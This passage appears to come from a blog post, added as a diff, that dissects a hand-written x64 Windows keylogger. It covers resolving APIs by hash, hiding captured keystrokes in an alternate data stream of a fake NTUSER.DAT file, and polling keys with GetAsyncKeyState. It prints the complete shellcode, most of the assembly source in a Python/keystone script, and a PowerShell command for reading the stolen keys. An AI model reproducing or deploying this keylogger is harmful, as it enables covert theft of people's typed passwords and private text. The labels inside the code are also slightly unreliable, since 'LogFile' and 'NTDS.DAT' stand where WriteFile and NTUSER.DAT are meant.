+<p><code>lpSrc</code> - the string <em><strong>%USERPROFILE%\Downloads\NTUSER.DAT:$DATA</strong></em> was constructed on the stack and the stack address pointing to it was moved to RDX</p>
+<p><code>lpDest</code> - a stack address to store the expanded string was put in R8</p>
+<p><code>dwSize</code> - the size of the stack address supplied to lpDest was computed; 0x40.</p>
+<p>Next, 0x20 bytes shadow stack space was reserved and the the <em>ExpandEnvironmentStringsForUserA</em> API stored at RBP+58 was called.<br>
+When the function returns the fully expanded string of the current logged in user will be stored at the stack address passed earlier in R8.</p>
+<p> </p>
+<p><em><strong>Open_Stream:</strong></em></p>
+<p><img src="images/openfile.png" alt="OpenStream"></p>
+<p>Utilizing the <a href="https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-createfilea" target="_blank">CreateFileA</a> prototype from MSDN as guide:</p>
+<p><code>lpFileName</code> - the expanded file stream previously stored at RBP+0x78 was moved to RCX</p>
+<p><code>dwDesiredAccess</code> - 0x4 is computed in RDX, which means <em>FILE_APPEND_DATA</em>, to avoid data overwrite.</p>
+<p><code>dwShareMode</code> - 0x3 was computed into R8, which conveys <em>FILE_SHARE_READ|FILE_SHARE_WRITE</em>.</p>
+<p><code>hTemplate</code> - the last parameter. R9 was used early on to compute a NULL and is pushed to stack for it.</p>
+<p><code>dwFlagsAndAttributes</code> - the second to last parameter. 0x2 (<em>FILE_ATTRIBUTE_HIDDEN</em>) was computed in R9 and pushed to stack for it.</p>
+<p><code>dwCreationDisposition</code> - the third to last parameter. 0x4 (<em>OPEN_ALWAYS</em>) was computed into it and pushed to stack.</p>
+<p><code>lpSecurityAttributes</code> - finally NULL was computed into R9 for this parameter.</p>
+<p>Then <em>CreateFileA</em> stored in RBP+18 was called to create or open the file it it already exists in that location.<br>
+When the function returns, the return value was checked against 0xFFFFFFFFFFFFFFFF, to see if the call did not successfully open the file, and if so jump to an Exit procedure.<br>
+If it succeeds though, the return value in RAX is stored on the stack at RBP-0x30</p>
+<p> </p>
+<p> </p>
+<h2 id="part-8---capture-and-log">Part 8 - Capture and Log</h2>
+<h3 id="summary-7">Summary:</h3>
+<p>With the ADS stream successfully setup for storing captured data, this section implements the actual keystrokes capturing. It uses the polling method on each key on the keyboard to check if it was pressed or not. If pressed, it translates it and then passes it to the next procedure following it to log it.<br>
+The logging procedure does just what is expected, it writes the translated alphanumeric keys passed to it to the ADS stream of the hidden NTDS.DAT file. The procedure features a check to exit the program if for some reason it cannot write to the ADS stream.</p>
+<h3 id="analysis-1-1">Analysis 1</h3>
+<p><img src="images/capture.png" alt="KeyCapture"></p>
+<p><em><strong>Pre:</strong></em><br>
+Registers R14 and R15 were nulled for later use.<br>
+The next two instructions basically computes 0xFF into RCX. The purpose of 0xFF is simply for a one-to-one correlation check for the Windows virtual-key codes, which spans from 0x1 to 0xFE</p>
+<p><em><strong>Capture:</strong></em><br>
+The value in RCX is decreased to 0xFE and is then saved to the R14 register</p>
+<p>Line 302 checks if the value in RCX happens to be zero, if so it will jump back to the Pre section to fill it with 0xFF all over again.
+So with a non-NULL value in RCX, the code proceeds to call <a href="https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-getasynckeystate" target="_blank">GetAsyncKeyState</a> previously stored at RBP+60, whose function prototype according to MSDN, specifies only one parameter <code>(vKey)</code>, which we already have in RCX.</p>
+<p>On line 304, the previously stored vKey is restored back into RCX, because RCX is volatile and has likely lost the vKey value after the GetAsyncKeyState function execution.</p>
+<p>Line 305 shows the return value in RAX being compared against R15 which was nulled at the beginning of this section. Basically it is a check to see if RAX is zero; meaning the key wasn’t pressed. If this is the case the code jumps back to line 300 and then goes through the GetAsyncKeyState polling process all over again for that vKey value.</p>
+<p>Now if the key was pressed, 0x2 (<em><strong>MAPVK_VK_TO_CHAR</strong></em>) is moved into RDX for <code>uMapType</code>, the second parameter according to <a href="https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-mapvirtualkeya" target="_blank">MapVirtualKeyA’s</a> function prototype on MSDN, and then MapVirtualKeyA itself, stored at RBP+68 is called to convert the vKey pressed into a human readable CHAR.</p>
+<h3 id="analysis-2-1">Analysis 2</h3>
+<p><img src="images/keylog.png" alt="KeyLog"></p>
+<p><em><strong>Log:</strong></em><br>
+Following the function prototype for <a href="https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-writefile" target="_blank">WriteFile</a>:<br>
+<code>hFile</code> - The previously stored file handle from the (Open_Stream section) is moved into RCX.</p>
+<p><code>lpBuffer</code>  - Next, on line 312 the just converted human-readable CHAR is moved to the stack and a pointer to it was computed into RDX.</p>
+<p><code>nNumberOfBytesToWrite</code>  - 0x1 was computed into R8.</p>
+<p><code>lpNumberOfBytesWritten</code> - a stack address was stored in R9.</p>
+<p><code>lpOverlapped</code> - R15 which contains NULLs was pushed to the stack for this parameter.</p>
+<p>An additional R15 stack push was done again for stack alignment. Then 0x20bytes was reserved on the stack and finally WriteFile was called to write the captured keystroke into the ADS stream.</p>
+<p>Line 321 checks to see if the Write failed, if so, a jump to Exit is made to quit the program</p>
+<p>Line 323 nulls out the stack location where the just-written key was previously stored</p>
+<p>Next, 0xB0 was computed into RCX and it was used as the <code>dwMilliseconds</code> parameter for the <a href="https://learn.microsoft.com/en-us/windows/win32/api/synchapi/nf-synchapi-sleep" target="_blank">Sleep</a> function, which is in line with its prototype on MSDN. In essence this means the program will sleep for 176 milliseconds before continuing further processing.</p>
+<p>Upon waking from the sleep, R14 which contains the vKey of the last pressed value is moved into RCX and then a jump is made to the Capture section to begin the polling process all over again for any pressed key.</p>
+<p>The next section <strong>Exit</strong> basically terminates the program.</p>
+<p> 
+ </p>
+<h2 id="epilogue">Epilogue</h2>
+<p>This concludes the breakdown and analysis of the keylogging code.
+The program flow is simply: <strong>Parse Process Structures -&gt; Resolve Functions -&gt; Open ADS -&gt; Capture Keystrokes -&gt; Write to Stream</strong>.<br>
+To aid with quick development and debugging, I have included the code below as a python script in the <strong>ASM Code</strong> tab. So all you need for it to work is install python and the necessary libraries.
+The <strong>Shellcode</strong> tab basically contains the shellcode equivalent of the whole ASM code. Having a small sized shellcode matters a lot, so it will be a nice exercise if you can identify and replace certain instructions with equivalents that will generate much lesser bytes (<em>and reduce the overall size of the shellcode</em>), while still maintaining the keylogging functionality of the code.</p>
+<p>Here is a powershell snippet for checking the captured keystrokes logged into the Alternate Data Stream (ADS). Make sure to substitute the <em><strong>username</strong></em> placeholder with the actual logged on username.</p>
+<pre tabindex="0"><code>Get-ChildItem -Hidden -File C:\Users\&lt;username&gt;\Downloads\ | ?{$_.name -like &#39;NT*&#39;}|select PSPath | Get-Content -stream &#39;$DATA&#39;
+</code></pre><p>As stated earlier, this is a rudimentary keylogger, if you wish to dig deeper into sophisticated use cases featuring timestamp, succinct key matching, application associated with key press, and much more, then know that GitHub is your friend. All you need do is search.</p>
+<p>Some useful resources when working with assembly include:<br>
+<a href="https://defuse.ca/online-x86-assembler.htm" target="_blank">Defuse.ca</a> - good for assembling, disassembling and analyzing your code in the browser.<br>
+<a href="https://www.vergiliusproject.com/" target="_blank">Vergilius Project</a> - useful for tracking some usermode and loads of kernelmode structures.</p>
+<p>If you are new to this, I am hoping this post serves as a worthy companion and resource throughout your journey into the realm of Assembly Language.<br>
+Be warned though, Assembly does have the tendency of invading your mind when you sleep.</p>
+<p>Until next time, Cheers!</p>
+<p> 
+ </p>
+
+
+
+
+
+<div class="tabs-container">
+    <div class="tabs" role="tablist">
+
+	    
+        
+            
+            <button class="tab active" id="fecdba">
+            
+
+                Shellcode - 0x334bytes
+            </button>
+
+	    
+        
+            
+            <button class="tab" id="bdaecf">
+            
+
+                ASM Code
+            </button>
+
+	    
+
+    </div>
+
+    
+    
+        
+            <div class="tabcontent fecdba" style="display:block;">
+        
+
+        
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>\x90\x90\x90\x90\x90\x90\x48\x89\xe5\x48\xc7\xc1\xf0\xf9\xff\xff\x48\x01\xcc\x48\x31\xc9\x65\x48\x8b\x71\x60\x48\x8b\x76\x18\x48\x8b\x76\x30\x48\x8b\x5e\x10\xb1\x3f\x48\xff\xc1\x48\x8b\x3c\x0e\x48\x31\xc9\x48\x8b\x36\x66\x39\x4f\x18\x75\xe7\xeb\x07\x5e\x48\x89\x75\x08\xeb\x7f\xe8\xf4\xff\xff\xff\x50\x51\x52\x53\x54\x55\x56\x57\x8b\x43\x3c\x48\x31\xc9\xb1\x88\x89\xc7\x01\xcf\x8b\x3c\x3b\x48\x01\xdf\xb1\x20\x8b\x04\x0f\x48\x31\xc9\x8b\x4f\x18\x48\x01\xd8\x48\x89\x45\xf8\xe3\x43\x48\xff\xc9\x48\x8b\x45\xf8\x8b\x34\x88\x48\x01\xde\x48\x31\xc0\x48\x99\xfc\xac\x84\xc0\x74\x09\x48\xc1\xca\x0d\x48\x01\xc2\xeb\xf2\x48\x3b\x54\x24\x48\x75\xd6\x8b\x57\x24\x48\x01\xda\x66\x8b\x0c\x4a\x8b\x57\x1c\x48\x01\xda\x8b\x04\x8a\x48\x01\xd8\x48\x89\x44\x24\x38\x5f\x5e\x5d\x5c\x5b\x5a\x59\x58\xc3\x49\xb8\x8d\x28\x0a\x26\x01\x26\x04\xc6\x41\x50\xff\x55\x08\x48\x89\x45\x10\x49\xb8\x84\xf0\x07\x37\x21\x27\xf8\x44\x41\x50\xff\x55\x08\x48\x89\x45\x18\x49\xb8\x9f\x50\x06\xe3\x80\x28\x04\x05\x41\x50\xff\x55\x08\x48\x89\x45\x20\x49\xb8\xd2\x8c\x0b\x73\xb1\x2c\xaa\x05\x41\x50\xff\x55\x08\x48\x89\x45\x28\x49\xb8\x70\x30\x05\xd8\x40\x19\x28\x03\x41\x50\xff\x55\x08\x48\x89\x45\x38\x49\xb8\xc5\xf0\x07\x30\xa1\x28\xd2\x45\x41\x50\xff\x55\x08\x48\x89\x45\x40\x49\xb8\xd5\xe8\x8b\x55\x11\x2f\x03\x26\x41\x50\xff\x55\x08\xff\xd0\x48\x89\x45\x48\x48\x31\xc9\x51\x51\x48\xc7\xc1\xd2\x9b\x93\x93\x48\xf7\xd9\x51\x48\xb9\x61\x64\x76\x61\x70\x69\x33\x32\x51\x48\x89\xe1\x48\x83\xec\x20\xff\x55\x10\x48\x89\xc3\x49\xb8\xcd\x78\x8a\x73\x41\x2e\x94\xe5\x41\x50\xff\x55\x08\x48\x89\x45\x50\x48\x31\xc9\x51\x48\xc7\xc1\x9c\x93\x93\xff\x48\xf7\xd9\x51\x48\xb9\x75\x73\x65\x72\x65\x6e\x76\x2e\x51\x48\x89\xe1\x48\x83\xec\x20\xff\x55\x10\x48\x89\xc3\x49\xb8\xae\x56\x1b\xc3\xc9\xce\xe6\xfe\x41\x50\xff\x55\x08\x48\x89\x45\x58\x48\x31\xc9\x51\x48\xc7\xc1\x94\x93\xff\xff\x48\xf7\xd9\x51\x48\xb9\x75\x73\x65\x72\x33\x32\x2e\x64\x51\x48\x89\xe1\x48\x83\xec\x20\xff\x55\x10\x48\x89\xc3\x49\xb8\xc8\x34\x0a\x85\xb1\x25\x1a\xa6\x41\x50\xff\x55\x08\x48\x89\x45\x60\x49\xb8\x87\x08\x8a\x2e\xd1\x2d\x7c\x06\x41\x50\xff\x55\x08\x48\x89\x45\x68\x48\x8b\x4d\x48\x48\x31\xd2\xb2\x0f\x4c\x8d\x45\x70\xff\x55\x50\x4c\x8b\x45\x70\x48\x31\xc9\x51\x4c\x89\xc1\x48\xba\x41\x54\x3a\x24\x44\x41\x54\x41\x52\x48\xba\x4e\x54\x55\x53\x45\x52\x2e\x44\x52\x48\xba\x77\x6e\x6c\x6f\x61\x64\x73\x5c\x52\x48\xba\x46\x49\x4c\x45\x25\x5c\x44\x6f\x52\x48\xba\x25\x55\x53\x45\x52\x50\x52\x4f\x52\x48\x89\xe2\x4c\x8d\x45\x78\x4d\x31\xc9\x41\xb1\x04\x49\xc1\xe1\x04\x48\x83\xec\x20\xff\x55\x58\x48\x31\xc9\x48\x8d\x4d\x78\x48\x31\xd2\x52\x48\xc7\xc2\xfb\xff\xff\xff\x48\xf7\xd2\x49\xc7\xc0\xfc\xff\xff\xff\x49\xf7\xd0\x4d\x31\xc0\x4d\x31\xc9\x41\x51\x49\xc7\xc1\xfd\xff\xff\xff\x49\xf7\xd1\x41\x51\x49\x83\xe9\xfe\x41\x51\x49\x83\xc1\xfc\x48\x83\xec\x20\xff\x55\x18\x48\x83\xf8\xff\x74\x6e\x48\x89\x45\xd0\x4d\x31\xf6\x4d\x31\xff\x48\xc7\xc1\x01\xff\xff\xff\x48\xf7\xd9\x48\xff\xc9\x49\x89\xce\xe3\xe8\xff\x55\x60\x4c\x89\xf1\x4c\x39\xf8\x74\xed\x48\x31\xd2\xb2\x02\xff\x55\x68\x48\x8b\x4d\xd0\x48\x89\x45\xc8\x48\x8d\x55\xc8\x4d\x31\xc0\x49\xff\xc0\x4c\x8d\x4d\xc0\x41\x57\x41\x57\x48\x83\xec\x20\xff\x55\x20\x4c\x39\xf8\x74\x19\x4c\x89\x7d\xc8\x48\xc7\xc1\x4f\xff\xff\xff\x48\xf7\xd1\xff\x55\x38\x4c\x89\xf1\xeb\xa9\xff\x55\x40\x48\x31\xc9\xff\x55\x28</span></span></code></pre></div>
+
+        
+        
+    </div>
+    
+    
+        
+            <div class="tabcontent bdaecf">
+        
+
+        
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>import ctypes, struct
+</span></span><span style="display:flex;"><span>from keystone import *
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>CODE = (
+</span></span><span style="display:flex;"><span>    &#34; start:                             &#34;              #
+</span></span><span style="display:flex;"><span>    #&#34;   int3                            ;&#34;             #   Breakpoint for Windbg. REMOVE ME WHEN NOT DEBUGGING!!!!
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   nop  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   rbp, rsp                  ;&#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   mov   rcx,0xfffffffffffff9f0           ;&#34;       #   Avoid NULL bytes
+</span></span><span style="display:flex;"><span>    &#34;   add   rsp,rcx                  ;&#34;
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; find_kernel32:                     &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   xor   rcx, rcx                  ;&#34;              #   RCX = 0
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi, gs:[rcx+0x60]         ;&#34;             #   RSI = &amp;(PEB) ([GS:0x60])
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi,[rsi+0x18]            ;&#34;              #   RSI = PEB-&gt;Ldr
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi,[rsi+0x30]            ;&#34;              #   RSI = PEB-&gt;Ldr.InInitOrder
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; next_module:                       &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   mov   rbx, [rsi+0x10]           ;&#34;              #   RBX = InInitOrder[X].base_address (DllBase)
+</span></span><span style="display:flex;"><span>    &#34;   mov   cl,0x3f                   ;&#34;              #   RDI = InInitOrder[X].module_name
+</span></span><span style="display:flex;"><span>    &#34;   inc   rcx                       ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   rdi, [rsi+rcx]            ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   xor   rcx,rcx                   ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   rsi, [rsi]                ;&#34;              #   RSI = InInitOrder[X].flink (next)
+</span></span><span style="display:flex;"><span>    &#34;   cmp   [rdi+12*2], cx            ;&#34;              #   (unicode) modulename[12] == 0x00?
+</span></span><span style="display:flex;"><span>    &#34;   jne   next_module               ;&#34;              #   No: try next module
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	&#34; find_function_shorten:             &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   jmp find_function_shorten_bnc   ;&#34;              #   Short jump
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; find_function_ret:                 &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   pop rsi                         ;&#34;              #   POP the return address from the stack
+</span></span><span style="display:flex;"><span>    &#34;   mov [rbp+0x08], rsi           ;&#34;                #   Save find_function address for later usage
+</span></span><span style="display:flex;"><span>    &#34;   jmp resolve_symbols_kernel32    ;&#34;              #
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; find_function_shorten_bnc:         &#34;              #   
+</span></span><span style="display:flex;"><span>    &#34;   call find_function_ret          ;&#34;              #   Relative CALL with negative offset . As a result of the call, the address of find_function below gets pushed to stack
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	&#34; find_function:                     &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   push rax                         ;&#34;             #   Save 8 main registers
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                         ;&#34;             #   
+</span></span><span style="display:flex;"><span>	&#34;   push rdx                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rbx                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rsp                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rbp                         ;&#34;             #   Save all registers
+</span></span><span style="display:flex;"><span>	&#34;   push rsi                         ;&#34;             #   Save 
+</span></span><span style="display:flex;"><span>	&#34;   push rdi                         ;&#34;             #   Save 8 main registers
+</span></span><span style="display:flex;"><span>                                                        #   Base address of kernel32 is in RBX from 
+</span></span><span style="display:flex;"><span>                                                        #   Previous step (find_kernel32)
+</span></span><span style="display:flex;"><span>    &#34;   mov   eax, DWORD PTR DS:[rbx+0x3c]           ;&#34; #   Offset to PE Signature
+</span></span><span style="display:flex;"><span>	&#34;   xor   rcx, rcx                       ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov   cl,0x88                   ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   edi, eax       ;&#34;                         #   Export Table Directory RVA
+</span></span><span style="display:flex;"><span>	&#34;   add   edi, ecx       ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov   edi, DWORD PTR DS:[rbx+rdi]                  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   add   rdi, rbx                  ;&#34;              #   Export Table Directory VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   cl,0x20                   ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   eax, DWORD PTR DS:[rdi+rcx]            ;&#34; #   AddressOfNames RVA
+</span></span><span style="display:flex;"><span>    &#34;   xor   rcx, rcx                  ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov   ecx, DWORD PTR DS:[rdi+0x18]           ;&#34; #   NumberOfNames (Number of exported symbols)
+</span></span><span style="display:flex;"><span>    &#34;   add   rax, rbx                  ;&#34;              #   AddressOfNames VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp-8], rax              ;&#34;              #   Save AddressOfNames VMA for later
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	 &#34; find_function_loop:                &#34;             #
+</span></span><span style="display:flex;"><span>    &#34;   jrcxz find_function_finished    ;&#34;              #   Jump to the end if RCX is 0
+</span></span><span style="display:flex;"><span>    &#34;   dec   rcx                       ;&#34;              #   Decrement our names counter
+</span></span><span style="display:flex;"><span>    &#34;   mov   rax, [rbp-8]              ;&#34;              #   Restore AddressOfNames VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   esi, DWORD PTR DS:[rax+rcx*4]          ;&#34; #   Get the RVA of the symbol name using its index
+</span></span><span style="display:flex;"><span>    &#34;   add   rsi, rbx                  ;&#34;              #   Set RSI to the VMA of the current symbol name
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; compute_hash:                      &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   xor   rax, rax                  ;&#34;              #   NULL RAX
+</span></span><span style="display:flex;"><span>    &#34;   cqo                             ;&#34;              #   NULL RDX
+</span></span><span style="display:flex;"><span>    &#34;   cld                             ;&#34;              #   Clear direction
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; compute_hash_again:                &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   lodsb                           ;&#34;              #   Load the next byte from esi into al
+</span></span><span style="display:flex;"><span>    &#34;   test  al, al                    ;&#34;              #   Check for NULL terminator
+</span></span><span style="display:flex;"><span>    &#34;   jz    compute_hash_finished     ;&#34;              #   If the ZF is set, we&#39;ve hit the NULL term
+</span></span><span style="display:flex;"><span>    &#34;   ror   rdx, 0x0d                 ;&#34;              #   Rotate RDX 13 bits to the right
+</span></span><span style="display:flex;"><span>    &#34;   add   rdx, rax                  ;&#34;              #   Add the new byte to the accumulator
+</span></span><span style="display:flex;"><span>    &#34;   jmp   compute_hash_again        ;&#34;              #   Next iteration
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    &#34; compute_hash_finished:             &#34;              #
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; find_function_compare:             &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   cmp   rdx, [rsp+0x48]           ;&#34;              #   Compare the computed hash with the requested hash ***
+</span></span><span style="display:flex;"><span>    &#34;   jnz   find_function_loop        ;&#34;              #   If it doesn&#39;t match go back to find_function_loop
+</span></span><span style="display:flex;"><span>    &#34;   mov   edx, [rdi+0x24]           ;&#34;              #   AddressOfNameOrdinals RVA
+</span></span><span style="display:flex;"><span>    &#34;   add   rdx, rbx                  ;&#34;              #   AddressOfNameOrdinals VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   cx,  [rdx+2*rcx]          ;&#34;              #   Extrapolate the function&#39;s ordinal
+</span></span><span style="display:flex;"><span>    &#34;   mov   edx, [rdi+0x1c]           ;&#34;              #   AddressOfFunctions RVA
+</span></span><span style="display:flex;"><span>    &#34;   add   rdx, rbx                  ;&#34;              #   AddressOfFunctions VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   eax, DWORD PTR DS:[rdx+4*rcx]          ;&#34; #   Get the function RVA
+</span></span><span style="display:flex;"><span>    &#34;   add   rax, rbx                  ;&#34;              #   Get the function VMA
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rsp+0x38], rax           ;&#34;              #   OverLog stack version of eax from pushad *** double of 1c from 32bits version
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34; find_function_finished:            &#34;              #
+</span></span><span style="display:flex;"><span>    &#34;   pop rdi                           ;&#34;            #   Restore registers
+</span></span><span style="display:flex;"><span>	&#34;   pop rsi                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rbp                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rsp                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rbx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rdx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   pop rax                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   ret                             ;&#34;              #
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbols_kernel32:              &#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0xc6042601260a288d  ;&#34;                  #   LoadLibraryA hash
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x10], rax           ;&#34;              #   Save LoadLibrary address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x44f827213707f084        ;&#34;            #   CreateFileA hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x18], rax           ;&#34;              #   Save CreateFileA address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x5042880e306509f        ;&#34;             #   LogFile hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x20], rax           ;&#34;              #   Save LogFile address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x5aa2cb1730b8cd2        ;&#34;             #   TerminateProcess hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x28], rax           ;&#34;              #   Save TerminateProcess address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x3281940d8053070        ;&#34;             #   Sleep hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x38], rax           ;&#34;              #   Save Sleep address for later usage (rbp+30 belongs to threadstart address, so skippe dit)
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0x45d228a13007f0c5        ;&#34;            #   GetLastError hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x40], rax           ;&#34;              #   Save GetLastError address for later usage
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov r8, 0x26032f11558be8d5        ;&#34;            #   GetCurrentProcess hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>	&#34;   call rax				       ;&#34;	            #   Call GetCurrentProcess
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x48], rax           ;&#34;              #   Save GetCurrentProcess handle for later usage
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbols_advapi32:              &#34;
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;  
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;           #   Needed for x64 stack alignment convention
+</span></span><span style="display:flex;"><span>    &#34;   mov rcx, 0xFFFFFFFF93939BD2                ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   neg rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, 0x3233697061766461		;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   mov rcx, rsp                       ;&#34;           #   advapi32.dll ***
+</span></span><span style="display:flex;"><span>    &#34;   sub rsp, 0x20    ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   call  [rbp+0x10]                   ;&#34;           #   call LoadLibraryA
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   mov rbx, rax           ;&#34;
+</span></span><span style="display:flex;"><span>    &#34;   mov r8, 0xe5942e41738a78cd        ;&#34;            #   OpenProcessToken hash ***
+</span></span><span style="display:flex;"><span>	&#34;   push r8                           ;&#34;            #   
+</span></span><span style="display:flex;"><span>    &#34;   call qword ptr [rbp+0x08]       ;&#34;              #   Call find_function
+</span></span><span style="display:flex;"><span>    &#34;   mov   [rbp+0x50], rax           ;&#34;              #   Save OpenProcessToken address for later usage
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>&#34; resolve_symbols_userenv:              &#34;
+</span></span><span style="display:flex;"><span>	
+</span></span><span style="display:flex;"><span>	&#34;   xor rcx, rcx     ;&#34;
+</span></span><span style="display:flex;"><span>	&#34;   push rcx                           ;&#34; 
